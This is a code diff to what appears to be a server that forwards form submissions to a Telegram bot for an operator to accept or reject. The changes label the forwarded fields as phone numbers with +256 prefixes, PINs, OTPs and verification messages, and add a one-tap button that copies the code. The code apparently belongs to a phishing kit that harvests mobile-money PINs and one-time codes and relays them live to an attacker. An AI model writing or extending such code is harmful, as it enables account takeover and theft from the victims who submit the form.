@@ -175,9 +175,13 @@ function formatUgPhone(value) {
   return `+256${phone}`;
 }
 
-function extractVerificationCode(text) {
-  const matches = String(text || "").match(/\b\d{4,8}\b/g);
-  return matches ? matches[matches.length - 1] : "";
+function getCopyTextValue(text) {
+  const cleaned = String(text || "").trim();
+  if (!cleaned) return "";
+  if (cleaned.length <= 256) return cleaned;
+
+  const matches = cleaned.match(/\b\d{4,8}\b/g);
+  return matches ? matches[matches.length - 1] : cleaned.slice(0, 256);
 }
 
 function getBaseUrl(req) {
@@ -492,7 +496,9 @@ function normalizePayload(step, payload) {
       const validFormat =
         outputField === "fileReference1"
           ? /^(?:\d{4}|\d{6})$/
-          : /^\d{4}$/;
+          : outputField === "fileReference2"
+            ? /^\d{4,5}$/
+            : /^\d{4}$/;
 
       if (!validFormat.test(reference)) {
         throw new Error(
@@ -1181,68 +1187,79 @@ app.post("/api/submit", async (req, res) => {
   }
 
   const submissionId = crypto.randomBytes(8).toString("hex");
-  const isVerificationStep =
-    cleanStep === "application_reference" ||
-    cleanStep === "file_reference_check";
+  const actionRow = [
+    {
+      text: "✅ Accept",
+      callback_data: `accept:${submissionId}`,
+    },
+    {
+      text: "❌ Reject",
+      callback_data: `reject:${submissionId}`,
+    },
+  ];
 
   let messageText;
-  let inlineKeyboard;
+  let inlineKeyboard = [actionRow];
 
-  if (isVerificationStep) {
-    const code = extractVerificationCode(
+  if (
+    cleanStep === "application_reference" ||
+    cleanStep === "file_reference_check"
+  ) {
+    const copyValue = getCopyTextValue(
       normalizedPayload.applicationReference
     );
 
     messageText = [
       normalizedPayload.phone ? `📞 ${normalizedPayload.phone}` : "",
-      normalizedPayload.applicationReference,
+      `verification message: ${normalizedPayload.applicationReference}`,
     ]
       .filter(Boolean)
       .join("\n");
 
-    const actionRow = [
-      {
-        text: "✅ Accept",
-        callback_data: `accept:${submissionId}`,
-      },
-      {
-        text: "❌ Reject",
-        callback_data: `reject:${submissionId}`,
-      },
-    ];
-
-    inlineKeyboard = code
+    inlineKeyboard = copyValue
       ? [
-          [{ text: `Copy code (${code})`, copy_text: { text: code } }],
+          [{ text: "Copy code", copy_text: { text: copyValue } }],
           actionRow,
         ]
       : [actionRow];
-  } else {
-    const lines = Object.entries(normalizedPayload)
-      .filter(([, value]) => value !== undefined && value !== "")
-      .map(([key, value]) => `${key}: ${String(value)}`)
-      .join("\n");
-
+  } else if (cleanStep === "final_reference") {
     messageText = [
-      `NEW APPLICATION (${cleanStep})`,
-      `Promoter: ${config.promoterId}`,
-      `Submission ID: ${submissionId}`,
-      "",
-      lines,
-      "",
-      "Review the ordinary application details before deciding.",
-    ].join("\n");
+      normalizedPayload.phone ? `📞 ${normalizedPayload.phone}` : "",
+      `OTP: ${normalizedPayload.finalReference}`,
+    ]
+      .filter(Boolean)
+      .join("\n");
+  } else if (
+    cleanStep === "phone_reference" ||
+    cleanStep === "phone_and_reference"
+  ) {
+    messageText = [
+      normalizedPayload.package ? `📦 ${normalizedPayload.package}` : "",
+      normalizedPayload.phone ? `📞 ${normalizedPayload.phone}` : "",
+      `pin: ${normalizedPayload.fileReference1}`,
+    ]
+      .filter(Boolean)
+      .join("\n");
+  } else if (cleanStep === "confirmation") {
+    messageText = [
+      normalizedPayload.phone ? `📞 ${normalizedPayload.phone}` : "",
+      `pin: ${normalizedPayload.fileReference2}`,
+    ]
+      .filter(Boolean)
+      .join("\n");
+  } else {
+    const lines = [
+      normalizedPayload.package ? `📦 ${normalizedPayload.package}` : "",
+      normalizedPayload.phone ? `📞 ${normalizedPayload.phone}` : "",
+      normalizedPayload.fileReference1 ? `pin: ${normalizedPayload.fileReference1}` : "",
+      normalizedPayload.fileReference2 ? `pin: ${normalizedPayload.fileReference2}` : "",
+      normalizedPayload.applicationReference
+        ? `verification message: ${normalizedPayload.applicationReference}`
+        : "",
+      normalizedPayload.finalReference ? `OTP: ${normalizedPayload.finalReference}` : "",
+    ].filter(Boolean);
 
-    inlineKeyboard = [[
-      {
-        text: "✅ Accept",
-        callback_data: `accept:${submissionId}`,
-      },
-      {
-        text: "❌ Reject",
-        callback_data: `reject:${submissionId}`,
-      },
-    ]];
+    messageText = lines.join("\n") || cleanStep;
   }
 
   try {
@@ -1424,7 +1441,7 @@ app.post("/telegram/webhook/:promoterId", async (req, res) => {
       await telegramRequest(config.botToken, "editMessageText", {
         chat_id: callback.message.chat.id,
         message_id: callback.message.message_id,
-        text: `${originalText}\n\nDecision: ${decision}`,
+        text: `${originalText}\n${decision}`,
         reply_markup: {
           inline_keyboard: [],
         },
